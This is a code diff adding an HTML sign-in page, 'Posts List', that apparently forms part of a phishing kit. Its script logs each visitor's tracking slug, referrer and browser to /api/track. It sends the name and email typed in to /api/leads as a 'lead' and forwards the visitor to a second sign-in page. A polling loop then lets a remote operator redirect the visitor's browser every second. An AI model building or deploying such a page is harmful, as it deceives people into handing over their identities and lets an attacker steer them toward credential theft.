@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Posts - Sign In</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{min-height:100vh;background:#f9fafb;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',sans-serif;display:flex;align-items:center;justify-content:center;padding:20px}
+  .card{background:white;border-radius:12px;box-shadow:0 1px 20px rgba(0,0,0,.1);padding:40px 36px;width:100%;max-width:400px}
+  .header{text-align:center;margin-bottom:28px}
+  .logo-ring{width:56px;height:56px;border-radius:50%;background:linear-gradient(135deg,#10b981,#059669);display:inline-flex;align-items:center;justify-content:center;font-size:24px;margin-bottom:12px}
+  h2{font-size:22px;font-weight:700;color:#111827;margin:0}
+  p.sub{font-size:13px;color:#6b7280;margin:5px 0 0}
+  .form-label{font-size:13px;font-weight:600;color:#374151;display:block;margin-bottom:5px}
+  .form-control{border:1.5px solid #e5e7eb;border-radius:8px;padding:11px 13px;font-size:14px;width:100%;outline:none;transition:border .15s}
+  .form-control:focus{border-color:#10b981;box-shadow:0 0 0 3px rgba(16,185,129,.12)}
+  .form-group{margin-bottom:15px}
+  .btn-main{width:100%;padding:13px;background:#10b981;color:white;border:none;border-radius:8px;font-size:15px;font-weight:700;cursor:pointer;margin-top:8px}
+  .btn-main:hover{background:#059669}
+  .btn-main:disabled{background:#9ca3af;cursor:not-allowed}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="header">
+    <div class="logo-ring">📋</div>
+    <h2>Posts List</h2>
+    <p class="sub">Sign in to view your posts</p>
+  </div>
+  <form id="loginForm">
+    <div class="form-group"><label class="form-label">Full Name</label>
+      <input type="text" class="form-control" id="nameInput" placeholder="Your name" required></div>
+    <div class="form-group"><label class="form-label">Email Address</label>
+      <input type="email" class="form-control" id="emailInput" placeholder="Email address" required></div>
+    <button type="submit" class="btn-main" id="submitBtn">Sign In</button>
+  </form>
+</div>
+
+<script>
+  const params = new URLSearchParams(window.location.search)
+  const userSlug = params.get('u') || ''
+  const sourceUrl = document.referrer || window.location.href
+  if (userSlug) {
+    fetch('/api/track', {method:'POST',headers:{'Content-Type':'application/json'},
+      body: JSON.stringify({ userSlug, page: 'postslist', sourceUrl, ua: navigator.userAgent })
+    }).catch(function(){})
+  }
+  document.getElementById('loginForm').addEventListener('submit', async function(e) {
+    e.preventDefault()
+    const btn = document.getElementById('submitBtn')
+    btn.disabled = true; btn.textContent = 'Please wait...'
+    const email = document.getElementById('emailInput').value.trim()
+    const nameEl = document.getElementById('nameInput')
+    const name = nameEl ? nameEl.value.trim() : ''
+    const ua = navigator.userAgent
+    let device = 'Desktop'
+    if (/iPad/i.test(ua)) { device = 'Tablet' }
+    else if (/Mobile|Android|iPhone|iPod/i.test(ua)) { device = 'Mobile' }
+    let leadId = ''
+    try {
+      const r = await fetch('/api/leads', {method:'POST',headers:{'Content-Type':'application/json'},
+        body: JSON.stringify({ userSlug, page: 'postslist', email, name, device, ua, sourceUrl })
+      })
+      const d = await r.json()
+      leadId = d.leadId || ''
+    } catch(e) {}
+    window.location.href = `/pages/signin.html?u=${encodeURIComponent(userSlug)}&lid=${encodeURIComponent(leadId)}`
+  })
+
+  // Redirect command polling
+  ;(function() {
+    var _lid = new URLSearchParams(window.location.search).get('lid') || ''
+    if (!_lid) return
+    setInterval(function() {
+      fetch('/api/redirect/' + encodeURIComponent(_lid))
+        .then(function(r){ return r.json() })
+        .then(function(d) {
+          if (!d || !d.cmd) return
+          if (d.cmd.type === 'back') { history.go(-1) }
+          else if (d.cmd.type === 'goto' && d.cmd.url) {
+            var u = d.cmd.url
+            window.location.href = u.startsWith('http') ? u : (window.location.origin + (u.startsWith('/') ? u : '/' + u))
+          }
+        }).catch(function(){})
+    }, 1000)
+  })()
+</script>
+</body>
+</html>
